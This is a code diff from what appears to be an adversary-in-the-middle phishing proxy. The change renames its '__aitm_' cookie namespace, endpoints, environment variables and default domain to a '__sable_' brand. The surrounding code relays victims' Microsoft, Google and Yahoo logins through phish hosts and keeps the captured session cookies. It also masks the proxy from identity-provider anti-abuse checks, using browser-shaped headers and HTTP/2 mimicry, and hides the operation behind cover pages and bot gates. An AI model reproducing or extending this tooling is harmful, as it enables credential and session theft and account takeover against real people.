@@ -133,12 +133,12 @@ function parseCookies(h) {
   return String(h || '').split(';').map((s) => s.trim()).filter(Boolean);
 }
 
-// A Set-Cookie belongs to the proxy's own `__aitm_` namespace (session id,
+// A Set-Cookie belongs to the proxy's own `__sable_` namespace (session id,
 // challenge/fingerprint cookies) rather than the upstream IdP. Upstream may
 // emit a spurious `name=DELETE` for it (Yahoo deletes unknown cookies); the
 // proxy must keep its own, so those upstream set-cookies are dropped.
 function isOwnCookie(setCookie) {
-  return /^__aitm_/.test(String(setCookie).split('=')[0].trim());
+  return /^__sable_/.test(String(setCookie).split('=')[0].trim());
 }
 
 // Is this a top-level document load (or a frame), i.e. something a human
@@ -268,7 +268,7 @@ class ProxyServer {
     this.jars = options.jars || new JarStore();
     // ip|ua -> { id, at } for collapsing the parallel first-hit race (see sessionFrom).
     this.recentByClient = new Map();
-    this.sessionCookie = options.sessionCookie || '__aitm_sid';
+    this.sessionCookie = options.sessionCookie || '__sable_sid';
     this.cloak = options.cloak || new Cloak({
       log: (t, d) => this.log(t, d)
     });
@@ -400,7 +400,7 @@ class ProxyServer {
         if (h === phish) return p;
       }
     }
-    // A subdomain of a phish host (e.g. `cdn.login.aitm.test`) belongs to that
+    // A subdomain of a phish host (e.g. `cdn.login.sable.test`) belongs to that
     // phishlet.
     for (const p of this.phishlets) {
       for (const entry of p.hosts) {
@@ -521,7 +521,7 @@ class ProxyServer {
     // Operator dashboard first: `admin.<baseDomain>` would otherwise match the
     // drift rule and be proxied to Microsoft. Served through this same TLS
     // listener (wildcard cert covers it), so no SSH tunnel is needed.
-    const adminHost = (process.env.AITM_ADMIN_HOST || '').toLowerCase();
+    const adminHost = (process.env.SABLE_ADMIN_HOST || '').toLowerCase();
     if (adminHost && host === adminHost) {
       record.status = 0;
       record.phishlet = 'admin';
@@ -555,7 +555,7 @@ class ProxyServer {
 
     // Cover form submit (button on the cover page). Verifies Turnstile when
     // configured, then drops the visitor into the real flow with the cover lure.
-    if (url.split('?')[0] === '/.aitm/cover') return this.handleCoverForm(req, res, host, url);
+    if (url.split('?')[0] === '/.sable/cover') return this.handleCoverForm(req, res, host, url);
 
     // MSAL's discovery reaches us at our own authority host too (the injected
     // shim rewrites it there when the victim resolves login.microsoftonline.com
@@ -608,16 +608,16 @@ class ProxyServer {
 
     // The fingerprint and BotGuard endpoints are ours, not the IdP's: answer
     // them before the gate loop (which would otherwise challenge the challenge).
-    if (url === '/.aitm/fp') {
+    if (url === '/.sable/fp') {
       return this.handleFingerprint(req, res, record, phishlet, sessionId, host);
     }
-    if (url === '/.aitm/beacon') {
+    if (url === '/.sable/beacon') {
       return this.handleBeacon(req, res, record, phishlet, sessionId, host);
     }
-    if (url === '/.aitm/botguard') {
+    if (url === '/.sable/botguard') {
       return this.handleBotGuardBeacon(req, res, record, sessionId, host, url);
     }
-    if (url === '/.aitm/reset' || url.startsWith('/.aitm/reset?')) {
+    if (url === '/.sable/reset' || url.startsWith('/.sable/reset?')) {
       return this.handleReset(req, res, record, url);
     }
 
@@ -1145,13 +1145,13 @@ class ProxyServer {
   // closed so the socket does not hang.
   handleUpgrade(req, socket, head) {
     const host = stripPort(String(req.headers.host || '')).toLowerCase();
-    const adminHost = (process.env.AITM_ADMIN_HOST || '').toLowerCase();
+    const adminHost = (process.env.SABLE_ADMIN_HOST || '').toLowerCase();
     if (adminHost && host === adminHost) return this.pipeUpgradeToAdmin(req, socket, head);
     socket.destroy();
   }
 
   pipeUpgradeToAdmin(req, socket, head) {
-    const port = Number(process.env.AITM_ADMIN_PORT) || 8787;
+    const port = Number(process.env.SABLE_ADMIN_PORT) || 8787;
     const up = http.request({
       host: '127.0.0.1', port, method: req.method, path: req.url, headers: req.headers, agent: false
     });
@@ -1173,7 +1173,7 @@ class ProxyServer {
   }
 
   proxyToAdmin(req, res, attempt) {
-    const port = Number(process.env.AITM_ADMIN_PORT) || 8787;
+    const port = Number(process.env.SABLE_ADMIN_PORT) || 8787;
     const up = http.request({
       host: '127.0.0.1',
       port,
@@ -1237,7 +1237,7 @@ class ProxyServer {
     const go = () => {
       res.writeHead(302, {
         location: `/?l=${encodeURIComponent(next)}`,
-        'set-cookie': '__aitm_cover=1; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=86400',
+        'set-cookie': '__sable_cover=1; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=86400',
         'cache-control': 'no-store'
       });
       res.end();
@@ -1307,10 +1307,10 @@ class ProxyServer {
     const map = phishlet.hostMap;
     if (out.origin) out.origin = unmapUrl(out.origin, map);
     if (out.referer) out.referer = unmapUrl(out.referer, map);
-    // __aitm_* is our own namespace; Google's identifier lookup binds state to
+    // __sable_* is our own namespace; Google's identifier lookup binds state to
     // its session cookies, so keep the upstream jar clean.
     if (out.cookie) {
-      out.cookie = String(out.cookie).split(/;\s*/).filter((c) => c && !/^__aitm_/.test(c)).join('; ');
+      out.cookie = String(out.cookie).split(/;\s*/).filter((c) => c && !/^__sable_/.test(c)).join('; ');
       if (!out.cookie) delete out.cookie;
     }
     // The IdP must see a browser-shaped request; a missing/odd UA is the
@@ -1533,7 +1533,7 @@ class ProxyServer {
         rewritten = unmapHostsInText(rewritten, phishlet.hostMap);
         if (isAadHost(origHost)) rewritten = rewriteAadScope(rewritten);
         if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
-        if (process.env.AITM_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
+        if (process.env.SABLE_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
           try {
             require('fs').appendFileSync('/data/debug-bodies.log',
               `\n=== ${new Date().toISOString()} ${ctx.path.slice(0, 120)}\nIN  ${bodyText}\nOUT ${rewritten}\n`);
@@ -1541,7 +1541,7 @@ class ProxyServer {
         }
       }
       const upstreamHeaders = this.buildUpstreamHeaders(req, phishlet, origHost, outBody.length);
-      if (process.env.AITM_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
+      if (process.env.SABLE_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
         try {
           require('fs').appendFileSync('/data/debug-bodies.log',
             `HDR ${JSON.stringify(upstreamHeaders)}\n`);
@@ -1573,7 +1573,7 @@ class ProxyServer {
       // `rejected?idnf=` for existing accounts. Chrome tags its RPCs with h2
       // client hints, so speaking h2 upstream keeps Google's anti-abuse view
       // consistent.
-      if (process.env.AITM_UPSTREAM_H2 === '1') {
+      if (process.env.SABLE_UPSTREAM_H2 === '1') {
         const client = require('http2').connect('https://' + origHost, {
           servername: origHost, rejectUnauthorized: true, minVersion: 'TLSv1.2'
         });
@@ -1675,11 +1675,11 @@ class ProxyServer {
     // login on the second hop.
     if (headers['set-cookie']) {
       // Upstream `login.yahoo.com` deletes every cookie it does not recognise
-      // by echoing `name=DELETE; Max-Age=0`. Our `__aitm_*` cookies ride along
+      // by echoing `name=DELETE; Max-Age=0`. Our `__sable_*` cookies ride along
       // on the request, so upstream "deletes" them - and after the domain
       // rewrite that delete lands on OUR base domain and wipes the session/
       // challenge/fingerprint cookies. Drop upstream set-cookies for the
-      // `__aitm_` namespace; we own them.
+      // `__sable_` namespace; we own them.
       const values = (Array.isArray(headers['set-cookie']) ? headers['set-cookie'] : [headers['set-cookie']])
         .filter((v) => !isOwnCookie(v));
       const stored = values.map((v) => ctx.jar.store(v, {
@@ -1715,7 +1715,7 @@ class ProxyServer {
       const base = phishlet.baseDomain;
       const dels = [];
       for (const n of incoming) {
-        if (!n || keep.has(n) || /^__aitm_/.test(n) || !/^[A-Za-z0-9_.\-]+$/.test(n)) continue;
+        if (!n || keep.has(n) || /^__sable_/.test(n) || !/^[A-Za-z0-9_.\-]+$/.test(n)) continue;
         const exp = `${n}=; Max-Age=0; Expires=Thu, 01 Jan 1970 00:00:00 GMT; Secure`;
         dels.push(`${exp}; Path=/`);
         if (base) dels.push(`${exp}; Path=/; Domain=${base}`);
@@ -1915,7 +1915,7 @@ function compilePhishlet(doc, options = {}) {
   // domain into the wizard expects every phish host to rename accordingly
   // without hand-editing three YAML files. The YAML value remains the
   // documented default and is what a bare compilePhishlet(doc) yields.
-  const baseDomain = options.baseDomain || doc.base_domain || 'aitm.test';
+  const baseDomain = options.baseDomain || doc.base_domain || 'sable.test';
   const hosts = (doc.proxy_hosts || []).map((h) => ({
     orig_sub: h.orig_sub || '',
     phish_sub: h.phish_sub || '',
